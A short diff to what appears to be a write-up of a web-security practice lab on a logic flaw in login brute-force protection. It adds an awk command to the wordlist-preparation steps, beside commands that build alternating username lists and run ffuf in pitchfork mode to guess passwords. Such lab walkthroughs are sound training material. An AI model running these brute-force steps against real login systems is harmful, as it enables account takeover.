@@ -134,7 +134,10 @@ This lab is vulnerable due to a logic flaw in its password brute-force protectio
         ```sh
         seq 1 200 | awk 'NR % 2 != 0 {print "carlos"} NR % 2 == 0 {print "wiener"}' > usernames.txt
         ```
-    4. Modify passwords.txt wordlist, by adding `peter` after every password. Vim macros can accomplish it easily.
+    4. Modify passwords.txt wordlist, by adding `peter` after every password. Vim macros can accomplish it easily, or awk.
+        ```sh
+        awk '{print $0 "\npeter"}' passwords.txt > modified-passwords.txt
+        ```
     5. Fuzzzzzz fasterrrrr  uuuuuuuuuuuuuuuuuuuuuuuuuu fououuouououuuuuuuuuuuuuuuuuuul
         ```sh
         ffuf -request request.txt -w usernames.txt:FUZZ -w passwords.txt:BUZZ -c -mode pitchfork -t 1
